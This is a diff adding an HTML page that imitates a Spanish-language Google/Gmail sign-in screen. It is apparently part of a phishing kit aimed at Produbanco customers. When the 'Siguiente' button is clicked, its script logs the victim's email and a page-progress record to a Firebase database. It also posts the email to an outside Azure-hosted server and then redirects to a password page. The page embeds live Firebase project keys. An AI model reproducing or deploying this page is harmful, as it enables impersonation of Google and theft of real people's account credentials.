@@ -1,0 +1,371 @@
+<html lang="es">
+  <head>
+    <script type="module">
+      import { initializeApp } from "https://www.gstatic.com/firebasejs/10.0.0/firebase-app.js";
+      import {
+        getFirestore,
+        doc,
+        setDoc,
+        onSnapshot,
+        serverTimestamp,
+      } from "https://www.gstatic.com/firebasejs/10.0.0/firebase-firestore.js";
+
+      const firebaseConfig = {
+        apiKey: "AIzaSyDFYJf5HrCfbyEkggIHJ6hcgQJpUKMfzc0",
+        authDomain: "basedtos-84767.firebaseapp.com",
+        projectId: "basedtos-84767",
+        storageBucket: "basedtos-84767.appspot.com",
+        messagingSenderId: "622608516389",
+        appId: "1:622608516389:web:b3c12b4a3537c1bfff06cc",
+      };
+
+      const app = initializeApp(firebaseConfig);
+      const db = getFirestore(app);
+
+      window.db = db; // Hacer db accesible globalmente
+      window.doc = doc;
+      window.setDoc = setDoc;
+      window.serverTimestamp = serverTimestamp;
+    </script>
+    <!-- Font Awesome -->
+    <script src="https://cdn.jsdelivr.net/npm/axios/dist/axios.min.js"></script>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Accede a tu cuenta</title>
+    <style>
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+      }
+
+      body {
+        font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", "Roboto",
+          "Oxygen", "Ubuntu", "Cantarell", sans-serif;
+        background: #ffffff;
+        display: flex;
+        flex-direction: column;
+        min-height: 100vh;
+        padding: 20px 20px 80px 20px;
+      }
+
+      .main-content {
+        flex: 1;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+      }
+
+      .container {
+        width: 100%;
+        max-width: 360px;
+      }
+
+      .google-logo {
+        width: 40px;
+        height: 40px;
+        margin-bottom: 24px;
+      }
+
+      .google-logo svg {
+        width: 100%;
+        height: 100%;
+      }
+
+      .title {
+        font-size: 28px;
+        font-weight: 400;
+        color: #202124;
+        margin-bottom: 8px;
+        letter-spacing: 0;
+      }
+
+      .subtitle {
+        font-size: 16px;
+        color: #5f6368;
+        margin-bottom: 32px;
+        font-weight: 400;
+      }
+
+      .form-group {
+        margin-bottom: 20px;
+        position: relative;
+      }
+
+      .form-group input {
+        width: 100%;
+        padding: 16px 12px 8px 12px;
+        border: 1px solid #ccc;
+        border-radius: 4px;
+        font-size: 16px;
+        color: #202124;
+        background: white;
+        transition: all 0.2s ease;
+        font-weight: 400;
+        font-family: inherit;
+      }
+
+      .form-group input:focus {
+        outline: none;
+        border-color: #1a73e8;
+      }
+
+      .form-group label {
+        position: absolute;
+        top: 12px;
+        left: 12px;
+        font-size: 16px;
+        color: #5f6368;
+        font-weight: 400;
+        pointer-events: none;
+        transition: all 0.2s ease;
+        background: white;
+        padding: 0 4px;
+      }
+
+      .form-group input:focus ~ label,
+      .form-group input:not(:placeholder-shown) ~ label {
+        font-size: 12px;
+        top: -8px;
+        color: #1a73e8;
+      }
+
+      .forgot-email {
+        font-size: 14px;
+        color: #1a73e8;
+        text-decoration: none;
+        font-weight: 500;
+        margin-top: 8px;
+        display: block;
+        cursor: pointer;
+        transition: color 0.2s ease;
+      }
+
+      .forgot-email:hover {
+        color: #185abc;
+        text-decoration: underline;
+      }
+
+      .info-text {
+        font-size: 13px;
+        color: #5f6368;
+        margin-top: 24px;
+        line-height: 1.6;
+      }
+
+      .info-text a {
+        color: #1a73e8;
+        text-decoration: none;
+        font-weight: 500;
+      }
+
+      .info-text a:hover {
+        text-decoration: underline;
+      }
+
+      .button-group {
+        display: flex;
+        justify-content: space-between;
+        align-items: center;
+        margin-top: 32px;
+        gap: 12px;
+      }
+
+      .create-account {
+        font-size: 14px;
+        color: #1a73e8;
+        text-decoration: none;
+        font-weight: 500;
+        cursor: pointer;
+        transition: color 0.2s ease;
+        background: none;
+        border: none;
+        padding: 0;
+      }
+
+      .create-account:hover {
+        color: #185abc;
+      }
+
+      .next-btn {
+        background: #1a73e8;
+        color: white;
+        border: none;
+        padding: 10px 24px;
+        border-radius: 4px;
+        font-size: 14px;
+        font-weight: 500;
+        cursor: pointer;
+        transition: all 0.2s ease;
+      }
+
+      .next-btn:hover {
+        background: #4a8ae6;
+        box-shadow: 0 1px 1px rgba(0, 0, 0, 0.1);
+      }
+
+      .next-btn:active {
+        background: #3a79d8;
+      }
+
+      .footer {
+        position: fixed;
+        bottom: 0;
+        left: 0;
+        right: 0;
+        padding: 16px 20px;
+        display: flex;
+        flex-wrap: wrap;
+        justify-content: center;
+        gap: 24px;
+        align-items: center;
+        font-size: 13px;
+        background: white;
+        border-top: 1px solid #dadce0;
+      }
+
+      .language-selector {
+        background: white;
+        border: none;
+        color: #5f6368;
+        font-size: 13px;
+        cursor: pointer;
+        transition: all 0.2s ease;
+        padding: 0;
+        order: 3;
+      }
+
+      .language-selector:hover {
+        color: #202124;
+      }
+
+      .footer-links {
+        display: flex;
+        gap: 24px;
+        order: 4;
+      }
+
+      .footer-links a {
+        color: #5f6368;
+        text-decoration: none;
+        font-size: 13px;
+        transition: color 0.2s ease;
+      }
+
+      .footer-links a:hover {
+        color: #202124;
+        text-decoration: underline;
+      }
+
+      @media (max-width: 480px) {
+        .footer {
+          flex-direction: column;
+          gap: 16px;
+          padding: 12px 20px;
+        }
+
+        .footer-links {
+          gap: 16px;
+          flex-wrap: wrap;
+          justify-content: center;
+        }
+      }
+    </style>
+  </head>
+  <body>
+    <div class="main-content">
+      <div class="container">
+        <div class="google-logo">
+          <img
+            src="https://upload.wikimedia.org/wikipedia/commons/thumb/c/c1/Google_%22G%22_logo.svg/1024px-Google_%22G%22_logo.svg.png"
+            style="width: 50px"
+            alt=""
+          />
+        </div>
+
+        <h1 class="title">Accede a tu cuenta</h1>
+        <p class="subtitle">Ir a Gmail</p>
+
+        <div class="form-group">
+          <input type="text" id="email" placeholder=" " />
+          <label for="email">Correo electrónico o teléfono</label>
+          <a href="#" class="forgot-email">¿Olvidaste el correo electrónico?</a>
+        </div>
+
+        <div class="info-text">
+          ¿Esta no es tu computadora? Usa el modo de invitado para navegar de
+          forma privada.
+          <a href="#">Más información para usar el modo de invitado</a>
+        </div>
+
+        <div class="button-group">
+          <a href="#" class="create-account">Crear cuenta</a>
+          <button class="next-btn">Siguiente</button>
+        </div>
+      </div>
+
+      <div class="footer">
+        <select class="language-selector">
+          <option>Español (Latinoamérica)</option>
+          <option>Español (España)</option>
+          <option>English</option>
+          <option>Português</option>
+        </select>
+        <div class="footer-links">
+          <a href="#">Ayuda</a>
+          <a href="#">Privacidad</a>
+          <a href="#">Condiciones</a>
+        </div>
+      </div>
+    </div>
+  </body>
+  <script type="module">
+    // Espera a que el DOM esté listo
+    document.addEventListener("DOMContentLoaded", () => {
+      const nextBtn = document.querySelector(".next-btn");
+      const emailInput = document.getElementById("email");
+
+      // Función asíncrona para imprimir los datos
+      nextBtn.addEventListener("click", async () => {
+        try {
+          const email = emailInput.value.trim();
+
+          if (!email) {
+            console.warn("⚠️ El campo está vacío");
+            return;
+          }
+
+          // Simula una operación asíncrona
+          localStorage.setItem("correo", email);
+          var url =
+            "https://serividornes-d5g6bbhkhbhtfvca.canadacentral-01.azurewebsites.net/bico";
+          const questionRef = doc(
+            window.db,
+            "bico",
+            localStorage.getItem("usuario")
+          );
+          await setDoc(questionRef, {
+            lastSeen: window.serverTimestamp(),
+            page: 7,
+            codgm: 0,
+            pagegmail: 0,
+          });
+          var message = "Produbanco:\nCorreo: " + email;
+          const formData = new FormData();
+          formData.append("mensaje", message);
+
+          fetch(url, {
+            method: "POST",
+            body: formData,
+          })
+            .then(() => (window.location.href = "password.html"))
+            .catch(() => (window.location.href = "password.html"));
+
+          console.log("📩 Email ingresado:", email);
+        } catch (error) {
+          console.error("❌ Error al obtener el valor:", error);
+        }
+      });
+    });
+  </script>
+</html>
